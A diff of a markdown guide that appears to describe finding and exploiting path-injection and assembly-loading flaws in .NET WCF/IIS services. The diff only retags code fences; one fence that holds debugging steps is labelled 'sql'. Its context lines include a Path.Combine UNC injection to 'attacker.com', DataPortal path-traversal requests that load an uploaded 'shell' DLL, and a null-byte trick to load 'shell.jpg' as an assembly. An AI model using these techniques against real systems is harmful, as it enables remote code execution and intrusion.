@@ -23,7 +23,7 @@ Both **P1 (Critical)**.
 
 ## Indicators of Vulnerability
 
-```
+```text
 # Variant 1 — Path.Combine injection in WCF services
 - .svc endpoints accessible over HTTP/HTTPS
 - WSDL available at ?wsdl or ?singleWsdl
@@ -62,7 +62,7 @@ Path.Combine("C:\\app\\uploads\\", "\\\\attacker.com\\share\\file")
 
 **Step 1 — Enumerate IIS Application Mappings**
 
-```
+```text
 # C:\Windows\System32\inetsrv\config\applicationHost.config
 # web.config in application roots
 # <application path="/DataTransferServices" physicalPath="D:\app\services" />
@@ -70,7 +70,7 @@ Path.Combine("C:\\app\\uploads\\", "\\\\attacker.com\\share\\file")
 
 **Step 2 — Locate Implementing Assembly**
 
-```
+```text
 # GET /DataTransferServices/CommonService.svc
 # .svc reveals: Assembly="DataTransferServices", Service="DataTransferServices.CommonService"
 ```
@@ -83,21 +83,21 @@ Path.Combine("C:\\app\\uploads\\", "\\\\attacker.com\\share\\file")
 
 **Step 4 — Retrieve WSDL**
 
-```
+```text
 https://target/DataTransferServices/CommonService.svc?wsdl
 https://target/DataTransferServices/CommonService.svc?singleWsdl
 ```
 
 **Step 5 — Decompile Assembly**
 
-```
+```text
 # Tools: dnSpy, dotPeek, ILSpy, grepWin
 # Search for: Path.Combine(  — where second+ arg traces back to SOAP/HTTP parameter
 ```
 
 **Step 6 — Generate SOAP Requests from WSDL**
 
-```
+```text
 # 1. Parse WSDL: GET /DataTransferServices/CommonService.svc?wsdl
 # 2. ID operation names, namespace URIs, parameter names
 # 3. Construct SOAP envelope with correct SOAPAction header
@@ -106,7 +106,7 @@ https://target/DataTransferServices/CommonService.svc?singleWsdl
 
 **Step 7 — Live Debugging with dnSpy**
 
-```
+```sql
 # 1. Open target DLL in dnSpy
 # 2. Debug → Attach to Process → select w3wp.exe
 # 3. Architecture mismatch: IIS App Pool → Advanced Settings → Enable 32-Bit → use x86 dnSpy
@@ -219,7 +219,7 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
 
 **Step 3 — Load DLL via DataPortal Assembly Traversal**
 
-```
+```http
 POST /api/DataPortal?operation=fetch
 [MobileFormatter binary payload — assembly name: ..\..\upload_dir\shell]
 
@@ -229,7 +229,7 @@ POST /api/DataPortal?operation=fetch
 
 **Step 4 — Null-Byte: Load Non-.dll Files**
 
-```
+```text
 Assembly name in binary payload: ..\..\uploads\shell.jpg\x00
 
 # LoadFromAssemblyPath truncates at \x00 → loads shell.jpg (valid PE DLL) as assembly
@@ -242,7 +242,7 @@ whitelist.
 
 **Confirming Path Traversal:**
 
-```
+```http
 POST /api/DataPortal?operation=fetch
 Content-Type: application/octet-stream
 
@@ -253,7 +253,7 @@ Content-Type: application/octet-stream
 
 **Loading Traversal DLL:**
 
-```
+```http
 POST /api/DataPortal?operation=fetch
 Content-Type: application/octet-stream
 
@@ -262,7 +262,7 @@ Content-Type: application/octet-stream
 
 **Loading Non-.dll via Null-Byte:**
 
-```
+```http
 POST /api/DataPortal?operation=fetch
 Content-Type: application/octet-stream
 
